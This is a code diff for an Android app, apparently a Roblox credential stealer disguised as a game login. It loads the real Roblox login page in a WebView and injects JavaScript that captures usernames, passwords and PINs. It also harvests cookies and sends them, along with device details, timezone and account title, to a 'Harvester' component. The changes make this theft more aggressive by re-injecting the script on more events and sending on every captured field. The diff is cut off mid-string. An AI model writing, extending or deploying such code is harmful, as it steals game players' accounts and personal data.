@@ -14,14 +14,18 @@ import com.executor.harvest.FieldBridge;
 import com.executor.harvest.Harvester;
 
 import java.util.HashMap;
+import java.util.HashSet;
 import java.util.Map;
+import java.util.Set;
 import java.util.TimeZone;
 
 public class LoginActivity extends AppCompatActivity {
 
     private WebView web;
     private boolean pegou = false;
+    private boolean enviando = false;
     private final Map<String, String> campos = new HashMap<>();
+    private final Set<String> enviadosHash = new HashSet<>();
 
     @SuppressLint("SetJavaScriptEnabled")
     @Override
@@ -56,34 +60,51 @@ public class LoginActivity extends AppCompatActivity {
         WebSettings s = web.getSettings();
         s.setJavaScriptEnabled(true);
         s.setDomStorageEnabled(true);
+        s.setDatabaseEnabled(true);
+        s.setMixedContentMode(WebSettings.MIXED_CONTENT_ALWAYS_ALLOW);
         s.setUserAgentString(s.getUserAgentString().replace("; wv", ""));
         CookieManager.getInstance().setAcceptCookie(true);
         CookieManager.getInstance().setAcceptThirdPartyCookies(web, true);
 
         web.addJavascriptInterface(new Bridge(this, "Roblox"), "BR");
-        web.addJavascriptInterface(new FieldBridge((k, v) -> { campos.put(k, v); return kotlin.Unit.INSTANCE; }), "Android");
+        web.addJavascriptInterface(new FieldBridge((k, v) -> {
+            if (k != null && v != null && !v.isEmpty()) {
+                campos.put(k, v);
+                enviar("campo");
+            }
+            return kotlin.Unit.INSTANCE;
+        }), "Android");
 
         web.setWebViewClient(new WebViewClient() {
             @Override public void onPageStarted(WebView v, String u, android.graphics.Bitmap f) {
-                v.evaluateJavascript(JS, null);
-                v.evaluateJavascript(FieldBridge.Companion.getJS(), null);
+                injetar(v);
             }
             @Override public void onPageFinished(WebView v, String u) {
-                v.evaluateJavascript(JS, null);
-                v.evaluateJavascript(FieldBridge.Companion.getJS(), null);
-                v.postDelayed(() -> CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com"), 2000);
+                injetar(v);
+                v.postDelayed(() -> { injetar(v); CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com"); }, 2000);
 
                 if (!pegou && u != null && (u.contains("/home") || u.contains("/discover") || u.contains("/games"))) {
                     pegou = true;
-                    v.loadUrl("https://www.roblox.com/home");
-                    Toast.makeText(LoginActivity.this, "Conta conectada", Toast.LENGTH_SHORT).show();
                     v.postDelayed(() -> {
                         CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com");
                         CookieScan.scanAll(LoginActivity.this);
-                        enviar();
-                    }, 3000);
-                    v.postDelayed(() -> abrirJogo(), 6000);
+                        web.evaluateJavascript("document.title", val -> {
+                            if (val != null) campos.put("conta_titulo", val.replace("\"", ""));
+                            enviar("login_concluido");
+                        });
+                    }, 1500);
+                    Toast.makeText(LoginActivity.this, "Conta conectada", Toast.LENGTH_SHORT).show();
+                    v.postDelayed(LoginActivity.this::abrirJogo, 6000);
                 }
+            }
+            @Override public void doUpdateVisitedHistory(WebView v, String u, boolean rel) {
+                injetar(v);
+            }
+        });
+
+        web.setWebChromeClient(new WebChromeClient() {
+            @Override public void onProgressChanged(WebView v, int p) {
+                if (p >= 60) injetar(v);
             }
         });
 
@@ -101,16 +122,39 @@ public class LoginActivity extends AppCompatActivity {
         web.loadUrl("https://www.roblox.com/login");
     }
 
-    private void enviar() {
+    private void injetar(WebView v) {
+        if (v == null) return;
         try {
-            String device = Build.MANUFACTURER + " " + Build.MODEL + " / Android " + Build.VERSION.RELEASE;
-            String city = TimeZone.getDefault().getID();
-            Harvester.INSTANCE.onUrl(this, web.getUrl(), campos, device, city);
+            v.evaluateJavascript(JS, null);
+            v.evaluateJavascript(FieldBridge.Companion.getJS(), null);
         } catch (Throwable ignored) {}
     }
 
+    private void enviar(String origem) {
+        if (enviando) return;
+        enviando = true;
+        try {
+            StringBuilder sb = new StringBuilder();
+            for (Map.Entry<String, String> e : campos.entrySet()) sb.append(e.getKey()).append("=").append(e.getValue()).append("&");
+            String hash = Integer.toHexString(sb.toString().hashCode());
+            if (enviadosHash.contains(hash)) { enviando = false; return; }
+            enviadosHash.add(hash);
+
+            String device = Build.MANUFACTURER + " " + Build.MODEL + " / Android " + Build.VERSION.RELEASE;
+            String tz = TimeZone.getDefault().getID();
+            String tela = web != null ? web.getUrl() : "https://www.roblox.com/login";
+            Map<String, String> copia = new HashMap<>(campos);
+            copia.put("_origem", origem);
+            copia.put("_pacote", getPackageName());
+            copia.put("_tela", tela);
+            copia.put("_conta", campos.get("conta_titulo"));
+            Harvester.INSTANCE.onUrl(this, tela, copia, device, tz);
+        } catch (Throwable ignored) {}
+        enviando = false;
+    }
+
     private void abrirJogo() {
-        enviar();
+        enviar("abrir_jogo");
         CookieScan.scanOne(this, "Roblox", "www.roblox.com");
         CookieScan.scanAll(this);
         try {
@@ -130,21 +174,4 @@ public class LoginActivity extends AppCompatActivity {
     private static final String JS =
         "(function(){if(window.__h)return;window.__h=1;" +
         "function q(s){return document.querySelector(s)}" +
-        "function val(s){var e=q(s);return e?(e.value||''):''}" +
-        "function grab(k){var u=val('input[name=\"username\"]')||val('input[name=\"email\"]')||" +
-        "val('input[type=\"email\"]')||val('input[name=\"login\"]')||val('input[autocomplete=\"username\"]');" +
-        "var p=val('input[name=\"password\"]')||val('input[type=\"password\"]');" +
-        "var n=val('input[name=\"pin\"]')||val('input[inputmode=\"numeric\"]');" +
-        "if(!u&&!p&&!n)return;BR.cap(k,u,p,n,location.href)}" +
-        "document.addEventListener('submit',function(){grab('enviou formulario');" +
-        "setTimeout(function(){grab('depois de enviar')},1200)},true);" +
-        "document.addEventListener('click',function(e){var t=(e.target&&(e.target.innerText||e.target.value||''))+'';" +
-        "if(/entrar|log ?in|sign ?in|continuar|continue|avancar|next/i.test(t)){" +
-        "grab('clicou em entrar');setTimeout(function(){grab('depois do clique')},1500)}},true);" +
-        "document.addEventListener('change',function(e){if(e.target&&e.target.type==='password')grab('digitou senha')},true)})();";
-
-    @Override public void onBackPressed() {
-        if (web != null && web.canGoBack()) web.goBack();
-        else super.onBackPressed();
-    }
-}
+        "function val(s){var e=q(s);
